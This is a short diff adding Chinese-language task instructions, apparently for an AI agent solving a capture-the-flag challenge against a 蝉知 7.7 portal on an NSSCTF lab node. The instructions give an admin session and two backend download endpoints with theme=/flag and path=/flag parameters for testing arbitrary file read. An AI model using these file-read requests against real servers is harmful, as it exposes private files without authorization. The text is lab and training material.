@@ -1,0 +1,4 @@
+目标：在 http://node4.anna.nssnode.cn:21824/ （蝉知 7.7 企业门户）上确认后台任意文件读取并拿到后台 flag（形如 NSSCTF{...}）。已确认的前提：管理员口令可登录 /index.php?m=user&f=login，登录后 /admin.php 返回有效后台会话（会话名 adm，已验证 200）。不要再做弱口令爆破、不要再重新测绘、不要重复试探登录口——直接用后台会话确认文件读取：调用工具 confirm_file_read，session 参数填 adm，分别试
+① url=http://node4.anna.nssnode.cn:21824/admin.php?m=ui&f=downloadtheme 参数名 theme 值 /flag；
+② url=http://node4.anna.nssnode.cn:21824/admin.php?m=file&f=download 参数名 path 值 /flag。
+若两条都 refuted，再用 http_request 带 session=adm 请求 /admin.php?m=file&f=download&path=/flag 看响应差异。拿到 flag 后立即停止并写报告。
